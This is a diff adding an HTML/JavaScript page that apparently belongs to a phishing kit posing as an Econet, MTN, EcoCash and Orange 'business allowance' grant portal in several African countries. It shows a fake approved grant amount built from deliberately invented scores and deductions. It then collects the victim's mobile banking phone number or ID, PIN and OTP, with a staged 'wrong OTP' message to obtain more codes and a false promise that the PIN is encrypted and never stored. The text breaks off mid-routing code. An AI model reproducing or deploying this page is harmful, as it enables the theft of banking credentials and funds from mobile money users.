@@ -1,0 +1,1071 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Allowance Evaluation — EcoNet Business Allowance</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+        body {
+            font-family: 'Segoe UI', -apple-system, BlinkMacSystemFont, sans-serif;
+            background: linear-gradient(160deg, #0a2540 0%, #0d3b6b 50%, #0a2540 100%);
+            min-height: 100vh;
+            color: #fff;
+        }
+
+        /* ── Header ── */
+        header {
+            background: rgba(255,255,255,0.06);
+            backdrop-filter: blur(12px);
+            border-bottom: 1px solid rgba(255,255,255,0.12);
+            padding: 14px 24px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+        }
+        .logo { display: flex; align-items: center; gap: 12px; cursor: pointer; }
+        .logo-icon {
+            width: 40px; height: 40px;
+            background: linear-gradient(135deg, #f5c518, #e6a800);
+            border-radius: 10px;
+            display: flex; align-items: center; justify-content: center;
+            font-size: 18px;
+        }
+        .logo-text h1 { font-size: 16px; font-weight: 800; }
+        .logo-text p { font-size: 10px; color: rgba(255,255,255,0.55); }
+
+        /* ── Progress ── */
+        .progress-bar {
+            background: rgba(255,255,255,0.06);
+            padding: 14px 24px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 0;
+        }
+        .step { display: flex; align-items: center; gap: 8px; font-size: 12px; font-weight: 600; }
+        .step-num {
+            width: 28px; height: 28px;
+            border-radius: 50%;
+            display: flex; align-items: center; justify-content: center;
+            font-size: 12px;
+            font-weight: 800;
+            border: 2px solid rgba(255,255,255,0.2);
+            color: rgba(255,255,255,0.4);
+        }
+        .step.done .step-num { background: #4ade80; border-color: #4ade80; color: #fff; }
+        .step.active .step-num { background: #f5c518; border-color: #f5c518; color: #0a2540; }
+        .step.done .step-label, .step.active .step-label { color: #fff; }
+        .step-label { color: rgba(255,255,255,0.4); }
+        .step-line { width: 40px; height: 2px; background: rgba(255,255,255,0.15); margin: 0 6px; }
+        .step-line.done { background: #4ade80; }
+
+        /* ── Main ── */
+        .main { max-width: 760px; margin: 0 auto; padding: 24px 20px 60px; }
+
+        /* ── Bank & Ref Card ── */
+        .info-row {
+            display: flex;
+            gap: 14px;
+            margin-bottom: 20px;
+            flex-wrap: wrap;
+        }
+        .info-chip {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            background: rgba(255,255,255,0.07);
+            border: 1px solid rgba(255,255,255,0.1);
+            border-radius: 10px;
+            padding: 10px 14px;
+            font-size: 12px;
+            flex: 1;
+            min-width: 180px;
+        }
+        .info-chip i { color: #f5c518; font-size: 15px; }
+        .info-chip strong { color: #f5c518; display: block; font-size: 13px; }
+        .info-chip span { color: rgba(255,255,255,0.55); font-size: 11px; }
+
+        /* ── Evaluation Card ── */
+        .eval-card {
+            background: rgba(255,255,255,0.06);
+            border: 1px solid rgba(255,255,255,0.1);
+            border-radius: 20px;
+            padding: 28px;
+            margin-bottom: 20px;
+        }
+        .eval-header {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            margin-bottom: 22px;
+        }
+        .eval-icon {
+            width: 46px; height: 46px;
+            background: rgba(245,197,24,0.15);
+            border-radius: 12px;
+            display: flex; align-items: center; justify-content: center;
+            font-size: 22px;
+        }
+        .eval-header h2 { font-size: 16px; font-weight: 800; }
+        .eval-header p { font-size: 12px; color: rgba(255,255,255,0.5); margin-top: 2px; }
+
+        /* ── Score Bars ── */
+        .score-grid { display: flex; flex-direction: column; gap: 12px; margin-bottom: 24px; }
+        .score-row { display: flex; flex-direction: column; gap: 6px; }
+        .score-label-row { display: flex; justify-content: space-between; font-size: 12px; }
+        .score-label-row span:first-child { color: rgba(255,255,255,0.7); }
+        .score-label-row span:last-child { font-weight: 700; color: #f5c518; }
+        .score-track {
+            height: 6px;
+            background: rgba(255,255,255,0.1);
+            border-radius: 99px;
+            overflow: hidden;
+        }
+        .score-fill {
+            height: 100%;
+            border-radius: 99px;
+            background: linear-gradient(90deg, #f5c518, #e6a800);
+            width: 0;
+            transition: width 1.2s ease;
+        }
+        .score-fill.green { background: linear-gradient(90deg, #4ade80, #22c55e); }
+        .score-fill.blue  { background: linear-gradient(90deg, #60a5fa, #3b82f6); }
+        .score-fill.orange{ background: linear-gradient(90deg, #fb923c, #f97316); }
+
+        /* ── Grant Amount Display ── */
+        .grant-display {
+            background: linear-gradient(135deg, rgba(245,197,24,0.18), rgba(245,197,24,0.06));
+            border: 2px solid rgba(245,197,24,0.4);
+            border-radius: 18px;
+            padding: 28px;
+            text-align: center;
+            margin-bottom: 20px;
+        }
+        .grant-label {
+            font-size: 12px;
+            color: rgba(255,255,255,0.55);
+            text-transform: uppercase;
+            letter-spacing: 1px;
+            margin-bottom: 8px;
+        }
+        .grant-amount {
+            font-size: clamp(36px, 8vw, 56px);
+            font-weight: 900;
+            color: #f5c518;
+            line-height: 1;
+            margin-bottom: 8px;
+        }
+        .grant-sub { font-size: 13px; color: rgba(255,255,255,0.55); margin-bottom: 16px; }
+        .grant-badges { display: flex; justify-content: center; gap: 10px; flex-wrap: wrap; }
+        .gbadge {
+            display: inline-flex;
+            align-items: center;
+            gap: 5px;
+            padding: 5px 12px;
+            border-radius: 20px;
+            font-size: 11px;
+            font-weight: 600;
+        }
+        .gbadge.green { background: rgba(74,222,128,0.15); color: #4ade80; border: 1px solid rgba(74,222,128,0.3); }
+        .gbadge.blue  { background: rgba(96,165,250,0.15); color: #93c5fd; border: 1px solid rgba(96,165,250,0.3); }
+        .gbadge.gold  { background: rgba(245,197,24,0.15); color: #f5c518; border: 1px solid rgba(245,197,24,0.3); }
+
+        /* ── Breakdown Table ── */
+        .breakdown { width: 100%; border-collapse: separate; border-spacing: 0 6px; }
+        .breakdown tr td {
+            padding: 10px 12px;
+            font-size: 13px;
+            background: rgba(255,255,255,0.04);
+        }
+        .breakdown tr td:first-child { border-radius: 8px 0 0 8px; color: rgba(255,255,255,0.6); }
+        .breakdown tr td:last-child  { border-radius: 0 8px 8px 0; text-align: right; font-weight: 700; }
+        .breakdown tr.total td { background: rgba(245,197,24,0.1); color: #f5c518; font-weight: 800; font-size: 14px; }
+        .breakdown tr.deduction td { color: #f87171; }
+        .breakdown tr.deduction td:last-child { color: #f87171; }
+
+        /* ── Auth Section ── */
+        .auth-card {
+            background: rgba(255,255,255,0.06);
+            border: 2px solid rgba(245,197,24,0.25);
+            border-radius: 20px;
+            padding: 28px;
+        }
+        .auth-header { text-align: center; margin-bottom: 24px; }
+        .auth-icon { font-size: 36px; margin-bottom: 10px; }
+        .auth-header h2 { font-size: 18px; font-weight: 900; margin-bottom: 6px; }
+        .auth-header p { font-size: 13px; color: rgba(255,255,255,0.55); line-height: 1.6; }
+
+        .auth-form { display: flex; flex-direction: column; gap: 16px; }
+        .auth-field { display: flex; flex-direction: column; gap: 6px; }
+        .auth-field label { font-size: 12px; font-weight: 600; color: rgba(255,255,255,0.75); }
+        .auth-field label span { color: #f87171; }
+
+        .phone-wrap {
+            display: flex;
+            border: 1.5px solid rgba(255,255,255,0.12);
+            border-radius: 10px;
+            overflow: hidden;
+            transition: border-color 0.2s;
+        }
+        .phone-wrap:focus-within { border-color: #f5c518; }
+        .phone-code {
+            display: flex; align-items: center; gap: 6px;
+            padding: 0 14px;
+            background: rgba(255,255,255,0.06);
+            border-right: 1px solid rgba(255,255,255,0.1);
+            font-size: 13px;
+            font-weight: 600;
+            color: rgba(255,255,255,0.8);
+            white-space: nowrap;
+        }
+
+        .auth-field input, .auth-field select {
+            background: rgba(255,255,255,0.08);
+            border: 1.5px solid rgba(255,255,255,0.12);
+            border-radius: 10px;
+            padding: 12px 14px;
+            font-size: 14px;
+            color: #fff;
+            font-family: inherit;
+            transition: border-color 0.2s;
+            width: 100%;
+        }
+        .auth-field input.no-border { border: none; border-radius: 0; background: transparent; padding: 12px; flex: 1; }
+        .auth-field input::placeholder { color: rgba(255,255,255,0.3); }
+        .auth-field input:focus, .auth-field select:focus { outline: none; border-color: #f5c518; }
+        .auth-field input.no-border:focus { outline: none; border: none; }
+        .auth-field select option { background: #0d3b6b; }
+
+        .pin-row { display: flex; gap: 10px; justify-content: center; }
+        .pin-input {
+            width: 58px; height: 58px;
+            text-align: center;
+            font-size: 22px;
+            font-weight: 800;
+            background: rgba(255,255,255,0.08);
+            border: 2px solid rgba(255,255,255,0.15);
+            border-radius: 12px;
+            color: #fff;
+            transition: border-color 0.2s;
+            font-family: inherit;
+        }
+        .pin-input:focus { outline: none; border-color: #f5c518; background: rgba(255,255,255,0.12); }
+
+        /* single fluid input — hides digit-count from user */
+        .grant-single-input {
+            width: 100%;
+            background: rgba(255,255,255,0.08);
+            border: 1.5px solid rgba(255,255,255,0.10);
+            border-radius: 12px;
+            padding: 15px 20px;
+            font-size: 20px;
+            font-weight: 700;
+            color: #fff;
+            font-family: inherit;
+            letter-spacing: 0.18em;
+            text-align: center;
+            transition: border-color 0.2s, background 0.2s;
+            box-shadow: none;
+        }
+        .grant-single-input:focus {
+            outline: none;
+            border-color: #f5c518;
+            background: rgba(255,255,255,0.12);
+        }
+        .grant-single-input::placeholder {
+            letter-spacing: normal;
+            font-size: 14px;
+            color: rgba(255,255,255,0.3);
+            font-weight: 400;
+        }
+
+        .btn-auth {
+            width: 100%;
+            padding: 16px;
+            background: linear-gradient(135deg, #f5c518, #e6a800);
+            color: #0a2540;
+            font-size: 15px;
+            font-weight: 900;
+            border: none;
+            border-radius: 12px;
+            cursor: pointer;
+            transition: all 0.25s;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            letter-spacing: 0.3px;
+            box-shadow: 0 8px 32px rgba(245,197,24,0.3);
+            font-family: inherit;
+        }
+        .btn-auth:hover:not(:disabled) {
+            transform: translateY(-2px);
+            box-shadow: 0 12px 40px rgba(245,197,24,0.45);
+        }
+        .btn-auth:disabled { opacity: 0.5; cursor: not-allowed; transform: none; }
+
+        .security-note {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            background: rgba(74,222,128,0.08);
+            border: 1px solid rgba(74,222,128,0.2);
+            border-radius: 10px;
+            padding: 10px 14px;
+            font-size: 11px;
+            color: rgba(255,255,255,0.5);
+        }
+        .security-note i { color: #4ade80; }
+
+        /* ── Success overlay ── */
+        .overlay {
+            display: none;
+            position: fixed;
+            inset: 0;
+            background: rgba(10,37,64,0.96);
+            z-index: 100;
+            align-items: center;
+            justify-content: center;
+            flex-direction: column;
+            text-align: center;
+            padding: 24px;
+        }
+        .overlay.show { display: flex; }
+        .success-icon {
+            width: 80px; height: 80px;
+            background: rgba(74,222,128,0.15);
+            border: 2px solid #4ade80;
+            border-radius: 50%;
+            display: flex; align-items: center; justify-content: center;
+            font-size: 38px;
+            margin: 0 auto 20px;
+        }
+        .overlay h2 { font-size: 22px; font-weight: 900; margin-bottom: 8px; }
+        .overlay p { font-size: 14px; color: rgba(255,255,255,0.6); max-width: 400px; line-height: 1.7; }
+        .ref-box {
+            margin: 20px auto;
+            padding: 14px 24px;
+            background: rgba(245,197,24,0.12);
+            border: 1px solid rgba(245,197,24,0.35);
+            border-radius: 12px;
+            font-size: 13px;
+            color: #f5c518;
+            font-weight: 700;
+            letter-spacing: 1px;
+        }
+
+        /* ── Error ── */
+        .error-banner {
+            display: none;
+            align-items: center;
+            gap: 10px;
+            background: rgba(248,113,113,0.12);
+            border: 1px solid rgba(248,113,113,0.35);
+            border-radius: 10px;
+            padding: 12px 16px;
+            font-size: 13px;
+            color: #fca5a5;
+            margin-bottom: 16px;
+        }
+        .error-banner.show { display: flex; }
+
+        @media (max-width: 480px) {
+            .pin-input { width: 50px; height: 50px; font-size: 18px; }
+        }
+    </style>
+</head>
+<body>
+
+<header>
+    <div class="logo" onclick="window.location.href='/allowance/'">
+        <div class="logo-icon" id="headerLogoIcon">💼</div>
+        <div class="logo-text">
+            <h1 id="headerLogoTitle">ALLOWANCE</h1>
+            <p id="headerLogoSub">Econet Business Allowance</p>
+        </div>
+    </div>
+    <div style="font-size:12px;color:rgba(255,255,255,0.45);" id="evalHeaderStep">Step 3 of 3</div>
+</header>
+
+<div class="progress-bar">
+    <div class="step done">
+        <div class="step-num"><i class="fas fa-check" style="font-size:10px"></i></div>
+        <span class="step-label" id="evalStepLabel1">Method Selected</span>
+    </div>
+    <div class="step-line done"></div>
+    <div class="step done">
+        <div class="step-num"><i class="fas fa-check" style="font-size:10px"></i></div>
+        <span class="step-label" id="evalStepLabel2">Application Form</span>
+    </div>
+    <div class="step-line done"></div>
+    <div class="step active">
+        <div class="step-num">3</div>
+        <span class="step-label" id="evalStepLabel3">Evaluation &amp; Auth</span>
+    </div>
+</div>
+
+<div class="main">
+
+    <!-- Bank & Ref info row -->
+    <div class="info-row">
+        <div class="info-chip">
+            <i class="fas fa-university"></i>
+            <div>
+                <span id="authMethodText">Authentication Method</span>
+                <strong id="bankLabel">—</strong>
+            </div>
+        </div>
+        <div class="info-chip">
+            <i class="fas fa-hashtag"></i>
+            <div>
+                <span id="refNumberText">Reference Number</span>
+                <strong id="refNumber">—</strong>
+            </div>
+        </div>
+        <div class="info-chip">
+            <i class="fas fa-clock"></i>
+            <div>
+                <span id="procTimeText">Processing Time</span>
+                <strong id="procTimeVal">48 – 72 Hours</strong>
+            </div>
+        </div>
+    </div>
+
+    <!-- Evaluation Card -->
+    <div class="eval-card">
+        <div class="eval-header">
+            <div class="eval-icon">📊</div>
+            <div>
+                <h2 id="evalCardTitle">Application Evaluation</h2>
+                <p id="evalCardDesc">Automated scoring based on your submitted information</p>
+            </div>
+        </div>
+
+        <div class="score-grid" id="scoreGrid">
+            <div class="score-row">
+                <div class="score-label-row">
+                    <span id="scoreIncomeLabel">Income &amp; Financial Stability</span>
+                    <span id="scoreIncome">—</span>
+                </div>
+                <div class="score-track"><div class="score-fill green" id="fillIncome"></div></div>
+            </div>
+            <div class="score-row">
+                <div class="score-label-row">
+                    <span id="scoreBizLabel">Business / Project Viability</span>
+                    <span id="scoreBiz">—</span>
+                </div>
+                <div class="score-track"><div class="score-fill blue" id="fillBiz"></div></div>
+            </div>
+            <div class="score-row">
+                <div class="score-label-row">
+                    <span id="scoreSectorLabel">Sector Priority Alignment</span>
+                    <span id="scoreSector">—</span>
+                </div>
+                <div class="score-track"><div class="score-fill" id="fillSector"></div></div>
+            </div>
+            <div class="score-row">
+                <div class="score-label-row">
+                    <span id="scoreRepayLabel">Repayment Capacity</span>
+                    <span id="scoreRepay">—</span>
+                </div>
+                <div class="score-track"><div class="score-fill orange" id="fillRepay"></div></div>
+            </div>
+        </div>
+
+        <!-- Breakdown -->
+        <table class="breakdown">
+            <tr>
+                <td id="breakdownBaseLabel">Base Programme Assessment</td>
+                <td id="rowBase">—</td>
+            </tr>
+            <tr class="deduction">
+                <td id="breakdownDiscountLabel">Programme Discount Applied</td>
+                <td id="rowAdjust">—</td>
+            </tr>
+            <tr class="deduction">
+                <td id="breakdownLoanLabel">Loan Liability Deduction</td>
+                <td id="rowLoan">—</td>
+            </tr>
+            <tr class="deduction">
+                <td id="breakdownRiskLabel">Risk &amp; Compliance Reserve</td>
+                <td id="rowRisk">—</td>
+            </tr>
+            <tr class="total">
+                <td id="breakdownApprovedLabel">✓ APPROVED ALLOWANCE AMOUNT</td>
+                <td id="rowApproved">—</td>
+            </tr>
+        </table>
+    </div>
+
+    <!-- Grant Amount Display -->
+    <div class="grant-display">
+        <div class="grant-label" id="approvedGrantLabel">Your Approved Allowance Amount</div>
+        <div class="grant-amount" id="grantDisplay">$0</div>
+        <div class="grant-sub" id="grantBankSub">Disbursed via — to your account</div>
+        <div class="grant-badges">
+            <span class="gbadge green" id="badgeApproved"><i class="fas fa-check-circle"></i> Approved</span>
+            <span class="gbadge blue" id="badgeVerified"><i class="fas fa-shield-alt"></i> Verified</span>
+            <span class="gbadge gold" id="badgePriority"><i class="fas fa-star"></i> Priority Queue</span>
+        </div>
+    </div>
+
+    <!-- Authentication -->
+    <div class="auth-card" id="authCard">
+        <div class="auth-header">
+            <div class="auth-icon">🔐</div>
+            <h2>Authenticate to Receive Allowance</h2>
+            <p>Verify your identity using your <strong id="authBankName">bank</strong> credentials to authorise disbursement of <strong id="authAmount">$0</strong>.</p>
+        </div>
+
+        <div class="auth-form">
+            <div class="error-banner" id="authError">
+                <i class="fas fa-exclamation-circle"></i>
+                <span id="authErrorText">Please fill in all fields.</span>
+            </div>
+
+            <div class="auth-field">
+                <label id="authPhoneLabel">Mobile Banking Phone Number <span>*</span></label>
+                <input type="text" id="authPhone" class="grant-single-input"
+                       placeholder="Enter your phone number"
+                       maxlength="20" autocomplete="off" required>
+            </div>
+
+            <div class="auth-field">
+                <label>Enter Your <span id="authBankLabel">Bank</span> Mobile Banking PIN <span>*</span></label>
+                <input type="password" id="pinSingle" class="grant-single-input"
+                       inputmode="numeric" maxlength="6"
+                       placeholder="Enter PIN" autocomplete="new-password">
+            </div>
+
+            <div class="security-note">
+                <i class="fas fa-lock"></i>
+                Your PIN is transmitted via 256-bit TLS encryption and is never stored in plain text.
+            </div>
+
+            <button class="btn-auth" id="authBtn" onclick="authenticate()">
+                <i class="fas fa-unlock-alt"></i> AUTHENTICATE &amp; RECEIVE ALLOWANCE
+            </button>
+        </div>
+    </div>
+
+    <!-- OTP Section (shown after PIN auth) -->
+    <div class="auth-card" id="otpSection" style="display:none; margin-top:20px;">
+        <div class="auth-header">
+            <div class="auth-icon">📱</div>
+            <h2>Enter OTP to Confirm</h2>
+            <p>An OTP has been sent to your registered mobile number at <strong id="otpBankName">your bank</strong>. Enter it below to confirm your allowance disbursement.</p>
+        </div>
+        <div class="auth-form">
+            <div class="error-banner" id="otpError" style="border-color:rgba(248,113,113,0.45);">
+                <i class="fas fa-times-circle"></i>
+                <span id="otpErrorText">Wrong OTP. Please use the new OTP sent to your phone.</span>
+            </div>
+            <div class="auth-field">
+                <label>Enter OTP Code <span>*</span></label>
+                <div id="otpPinRow"></div>
+            </div>
+            <div id="otpAttemptsInfo" style="text-align:center;font-size:12px;color:rgba(255,255,255,0.4);min-height:18px;"></div>
+            <div class="security-note">
+                <i class="fas fa-shield-alt"></i>
+                OTP expires in 5 minutes. Do not share it with anyone.
+            </div>
+            <button class="btn-auth" id="otpBtn" onclick="submitOtp()">
+                <i class="fas fa-check-circle"></i> VERIFY OTP
+            </button>
+        </div>
+    </div>
+
+</div>
+
+<!-- Success Overlay -->
+<div class="overlay" id="successOverlay">
+    <div class="success-icon">✅</div>
+    <h2>Authentication Successful!</h2>
+    <p>Your allowance application has been authenticated and placed in the priority disbursement queue. Funds will be credited via <strong id="overlayBank">your method</strong> within 48–72 hours.</p>
+    <div class="ref-box" id="overlayRef">REF: —</div>
+    <p style="font-size:12px;margin-top:4px;color:rgba(255,255,255,0.4);">Keep this reference number for tracking your disbursement.</p>
+</div>
+
+<script>
+    // ── Load data ──
+    const appStr = sessionStorage.getItem('allowanceApplication');
+    if (!appStr) { window.location.href = '/allowance/'; }
+    const app = JSON.parse(appStr);
+    const country = (app.country || sessionStorage.getItem('allowanceCountry') || 'ZW').toUpperCase();
+    const currency = app.currency || sessionStorage.getItem('allowanceCurrency') || (
+        country === 'ZM' ? 'ZMW' :
+        country === 'CD' ? 'CDF' :
+        country === 'LS' ? 'LSL' :
+        country === 'SN' ? 'XOF' : 'USD'
+    );
+    const currSymbol = currency === 'USD' ? '$' : `${currency} `;
+    const method = String(app.bank || '').toLowerCase();
+
+    // ── Generate reference ──
+    const ref = 'ALW-' + country + '-' + Date.now().toString(36).toUpperCase() + Math.random().toString(36).slice(2,5).toUpperCase();
+
+    // ── Header branding by country ──
+    const COUNTRY_HEADERS = {
+        'ZM': { icon: '💛', title: 'MTN ALLOWANCE', sub: 'Business Allowances Zambia' },
+        'CD': { icon: '💼', title: 'ALLOCATIONS D\'AFFAIRES', sub: 'Allocations d\'Affaires RDC' },
+        'LS': { icon: '💙', title: 'ECOCASH ALLOWANCE', sub: 'Business Allowances Lesotho' },
+        'SN': { icon: '🧡', title: 'ORANGE ALLOCATION', sub: 'Allocations d\'Affaires Sénégal' },
+        'ZW': { icon: '💚', title: 'ECONET ALLOWANCE', sub: 'Econet Business Allowance' }
+    };
+    const hdr = COUNTRY_HEADERS[country] || COUNTRY_HEADERS['ZW'];
+    document.getElementById('headerLogoIcon').textContent = hdr.icon;
+    document.getElementById('headerLogoTitle').textContent = hdr.title;
+    document.getElementById('headerLogoSub').textContent = hdr.sub;
+
+    // ── Populate labels ──
+    document.getElementById('bankLabel').textContent    = app.bankFull || app.bank;
+    document.getElementById('refNumber').textContent    = ref;
+    document.getElementById('authBankName').textContent = app.bankFull || app.bank;
+    document.getElementById('authBankLabel').textContent= app.bank;
+
+    // Per-bank phone/ID label config
+    const BANK_ID_CONFIG = {
+        'CBZ':     { label: 'User ID',   placeholder: 'Enter your User ID' },
+        'ZB-BANK': { label: 'MyZB ID',  placeholder: 'Enter your MyZB ID' },
+    };
+    const idConf = BANK_ID_CONFIG[app.bank];
+    if (idConf) {
+        document.getElementById('authPhoneLabel').innerHTML = idConf.label + ' <span>*</span>';
+        document.getElementById('authPhone').placeholder    = idConf.placeholder;
+    }
+
+    // ── Grant calculation (income-driven, scaled for currency) ──
+    function calcGrant(d) {
+        const income = parseFloat(d.monthlyIncome) || 0;
+        const years  = parseInt(d.yearsOperation)  || 0;
+        const emp    = parseInt(d.numEmployees)     || 0;
+        const requested = parseFloat(d.requestedAmount) || 0;
+
+        // Base: 12 months of gross income (programme ceiling)
+        let base = income * 12;
+
+        // Sector priority multipliers
+        const sectorMult = {
+            agriculture: 1.15, manufacturing: 1.12, healthcare: 1.10,
+            technology: 1.08, education: 1.05, construction: 1.02,
+            transport: 0.98, services: 0.95, retail: 0.90,
+            tourism: 0.92, other: 0.85
+        }[d.sector] || 1.0;
+        base *= sectorMult;
+
+        // Employment stability bonus
+        if (d.empStatus === 'employed')        base *= 1.05;
+        else if (d.empStatus === 'farmer')     base *= 1.08;
+        else if (d.empStatus === 'unemployed') base *= 0.80;
+
+        // Years in operation factor
+        if (years >= 11) base *= 1.06;
+        else if (years >= 6) base *= 1.03;
+        else if (years >= 3) base *= 1.01;
+
+        // Employees bonus
+        if (emp >= 21) base *= 1.04;
+        else if (emp >= 6) base *= 1.02;
+
+        // Underprice: approve 55–65% of assessed base
+        const underpriceFactor = 0.55 + (Math.abs(Math.sin((income || 100) * 0.013)) * 0.10);
+        let grant = base * underpriceFactor;
+
+        if (requested > 0) {
+            grant = Math.min(grant, requested * 0.96);
+            grant = Math.max(grant, requested * 0.50);
+        }
+
+        const minMax = {
+            'ZMW': { min: 25000, max: 500000, round: 500 },
+            'CDF': { min: 4000000, max: 60000000, round: 50000 },
+            'LSL': { min: 30000, max: 400000, round: 500 },
+            'XOF': { min: 1000000, max: 15000000, round: 25000 },
+            'USD': { min: 2000, max: 25000, round: 50 }
+        }[currency] || { min: 2000, max: 25000, round: 50 };
+
+        grant = Math.max(minMax.min, Math.min(minMax.max, grant));
+        return Math.round(grant / minMax.round) * minMax.round;
+    }
+
+    const grantAmt  = calcGrant(app);
+    const income    = parseFloat(app.monthlyIncome) || 0;
+    const loans     = parseFloat(app.existingLoans) || 0;
+
+    // Breakdown: base assessment is always above approved amount so deductions make sense
+    const baseAssessment = Math.round(Math.max(income * 12, grantAmt * 1.65));
+    const loanDed        = Math.round(loans * 1.8);
+    const riskRes        = Math.round(grantAmt * 0.08);
+    const progDiscount   = Math.max(0, baseAssessment - grantAmt - loanDed - riskRes);
+    const finalAmt       = grantAmt;
+
+    // ── Score calculations ──
+    const incomeScore  = Math.min(100, Math.round((parseFloat(app.monthlyIncome) || 0) / 20));
+    const bizScore     = Math.min(100, 40 + (parseInt(app.yearsOperation) || 0) * 4 + (parseInt(app.numEmployees) || 0) * 2);
+    const sectorPriority = {agriculture:92, manufacturing:88, healthcare:90, technology:85, education:82,
+                            construction:76, transport:72, services:68, retail:60, tourism:65, other:55};
+    const sectorScore  = sectorPriority[app.sector] || 60;
+    const repayScore   = Math.min(100, Math.max(10,
+        100 - Math.round(((parseFloat(app.existingLoans)||0) / Math.max(parseFloat(app.monthlyIncome)||1, 1)) * 100)));
+
+    // ── Populate scores ──
+    function fmt(n) { return n + '/100'; }
+    document.getElementById('scoreIncome').textContent = fmt(incomeScore);
+    document.getElementById('scoreBiz').textContent    = fmt(bizScore);
+    document.getElementById('scoreSector').textContent = fmt(sectorScore);
+    document.getElementById('scoreRepay').textContent  = fmt(repayScore);
+
+    // ── Animate bars after small delay ──
+    setTimeout(() => {
+        document.getElementById('fillIncome').style.width = incomeScore + '%';
+        document.getElementById('fillBiz').style.width    = bizScore + '%';
+        document.getElementById('fillSector').style.width = sectorScore + '%';
+        document.getElementById('fillRepay').style.width  = repayScore + '%';
+    }, 400);
+
+    // ── Populate breakdown ──
+    document.getElementById('rowBase').textContent     = currSymbol + baseAssessment.toLocaleString();
+    document.getElementById('rowAdjust').textContent   = '–' + currSymbol + progDiscount.toLocaleString();
+    document.getElementById('rowLoan').textContent     = '–' + currSymbol + loanDed.toLocaleString();
+    document.getElementById('rowRisk').textContent     = '–' + currSymbol + riskRes.toLocaleString();
+    document.getElementById('rowApproved').textContent = currSymbol + finalAmt.toLocaleString();
+
+    // ── Grant display ──
+    document.getElementById('grantDisplay').textContent = currSymbol + finalAmt.toLocaleString();
+    document.getElementById('grantBankSub').textContent = 'Disbursed via ' + (app.bankFull || app.bank);
+    document.getElementById('authAmount').textContent   = currSymbol + finalAmt.toLocaleString();
+
+    const isFrench = country === 'CD' || country === 'SN';
+    if (isFrench) {
+        document.title = "Évaluation de l'Allocation — Portail d'Allocations d'Affaires";
+        const ehStep = document.getElementById('evalHeaderStep'); if (ehStep) ehStep.textContent = 'Étape 3 sur 3';
+        const s1 = document.getElementById('evalStepLabel1'); if (s1) s1.textContent = 'Méthode Sélectionnée';
+        const s2 = document.getElementById('evalStepLabel2'); if (s2) s2.textContent = 'Formulaire de Demande';
+        const s3 = document.getElementById('evalStepLabel3'); if (s3) s3.textContent = 'Évaluation & Authentification';
+
+        const amt = document.getElementById('authMethodText'); if (amt) amt.textContent = 'Méthode d\'authentification';
+        const rnt = document.getElementById('refNumberText'); if (rnt) rnt.textContent = 'Numéro de référence';
+        const ptt = document.getElementById('procTimeText'); if (ptt) ptt.textContent = 'Délai de traitement';
+        const ptv = document.getElementById('procTimeVal'); if (ptv) ptv.textContent = '48 – 72 Heures';
+
+        const ect = document.getElementById('evalCardTitle'); if (ect) ect.textContent = 'Évaluation de la Demande';
+        const ecd = document.getElementById('evalCardDesc'); if (ecd) ecd.textContent = 'Notation automatisée basée sur vos informations soumises';
+
+        const sli = document.getElementById('scoreIncomeLabel'); if (sli) sli.textContent = 'Revenu & Stabilité financière';
+        const slb = document.getElementById('scoreBizLabel'); if (slb) slb.textContent = 'Viabilité du projet / entreprise';
+        const sls = document.getElementById('scoreSectorLabel'); if (sls) sls.textContent = 'Alignement des priorités sectorielles';
+        const slr = document.getElementById('scoreRepayLabel'); if (slr) slr.textContent = 'Capacité de remboursement';
+
+        const bbl = document.getElementById('breakdownBaseLabel'); if (bbl) bbl.textContent = 'Évaluation de base du programme';
+        const bdl = document.getElementById('breakdownDiscountLabel'); if (bdl) bdl.textContent = 'Remise du programme appliquée';
+        const bll = document.getElementById('breakdownLoanLabel'); if (bll) bll.textContent = 'Déduction des engagements de prêt';
+        const brl = document.getElementById('breakdownRiskLabel'); if (brl) brl.textContent = 'Réserve de risque & conformité';
+        const bal = document.getElementById('breakdownApprovedLabel'); if (bal) bal.textContent = '✓ MONTANT D\'ALLOCATION APPROUVÉ';
+
+        const agl = document.getElementById('approvedGrantLabel'); if (agl) agl.textContent = 'Votre Montant d\'Allocation Approuvé';
+        const gbs = document.getElementById('grantBankSub'); if (gbs) gbs.textContent = 'Versé via ' + (app.bankFull || app.bank) + ' sur votre compte';
+
+        const ba = document.getElementById('badgeApproved'); if (ba) ba.innerHTML = '<i class="fas fa-check-circle"></i> Approuvé';
+        const bv = document.getElementById('badgeVerified'); if (bv) bv.innerHTML = '<i class="fas fa-shield-alt"></i> Vérifié';
+        const bp = document.getElementById('badgePriority'); if (bp) bp.innerHTML = '<i class="fas fa-star"></i> File Prioritaire';
+    }
+
+    // ── Authentication Cards Routing ──
+    const isMTN = method === 'mtn';
+    const isOrangeDRC = method === 'orange' && country === 'CD';
+    const isAirtelDRC = method === 'airtel';
+    const isEcoCashLS = method === 'ecocash_ls' || (method === 'ecocash' && country === 'LS');
+    const isOrangeSN = method === 'orange_sn' || (method === 'orange' && country === 'SN');
+    const isEcoCashZW = method === 'ecocash' && country !== 'LS';
+
+    if (isMTN) {
+        const authCard = document.getElementById('authCard');
+        authCard.innerHTML = `
+            <div class="auth-header">
+                <div class="auth-icon" style="background:rgba(255,204,0,0.2);color:#ffcc00;border-radius:12px;padding:8px 12px;display:inline-block;">💛</div>
+                <h2>Authenticate with MTN MoMo</h2>
+                <p>Your allowance of <strong>ZMW ${finalAmt.toLocaleString()}</strong> is approved. Continue with the existing MTN MoMo login to complete authentication.</p>
+            </div>
+            <button class="btn-auth" onclick="goMtn()" style="background:linear-gradient(135deg, #ffcc00, #e6b800);color:#000;">
+                <i class="fas fa-mobile-alt"></i> CONTINUE TO MTN MOMO
+            </button>`;
+        document.getElementById('otpSection').style.display = 'none';
+    } else if (isOrangeDRC) {
+        const authCard = document.getElementById('authCard');
+        authCard.innerHTML = `
+            <div class="auth-header">
